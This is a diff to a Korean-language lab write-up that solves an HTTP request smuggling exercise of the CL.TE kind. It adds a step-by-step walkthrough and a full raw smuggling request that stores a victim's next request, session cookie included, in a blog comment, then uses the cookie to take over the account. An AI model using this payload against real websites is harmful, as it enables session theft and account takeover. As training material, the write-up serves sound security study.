@@ -12,19 +12,31 @@
 
 ## 풀이
 
-숨긴 요청을 댓글 등 저장 기능으로 만들어, 다음 사용자의 요청이 그 파라미터 값으로 저장되게 한다.
+CL.TE 밀반입으로 피해자의 다음 요청(쿠키 포함)을 댓글 본문에 캡처시킨다.
+
+1. 블로그 글에 댓글을 달고, 댓글 작성 요청에서 `comment` 파라미터가 **맨 마지막**에 오도록 본문 순서를 바꿔 여전히 동작하는지 확인.
+2. 밀반입 프리픽스로 댓글 작성 요청을 보내되 `Content-Length`를 크게(예: 400) 잡아 뒤따르는 피해자 요청이 `comment` 값으로 들어오게 한다:
 
 ```
+POST / HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 256
+Transfer-Encoding: chunked
+
 0
 
 POST /post/comment HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
 Content-Length: 400
-...
-comment=
+Cookie: session=your-session-token
+
+csrf=your-csrf-token&postId=5&name=Carlos&email=carlos%40x.net&website=&comment=test
 ```
 
-저장된 댓글에 피해자 요청(쿠키 포함)이 담긴다.
+3. 글을 보면 피해자 요청(쿠키 헤더 포함)이 댓글로 올라온다. 타임아웃이 나면 `Content-Length`를 줄인다.
+4. 그 Cookie로 피해자 계정에 접근한다.
 
 ## 포인트
 
-- 길이를 크게 잡아 다음 요청 전체를 캡처.
+- 밀반입 프리픽스의 큰 Content-Length가 뒤 사용자의 요청을 삼켜 댓글로 저장 → 세션 쿠키 탈취.
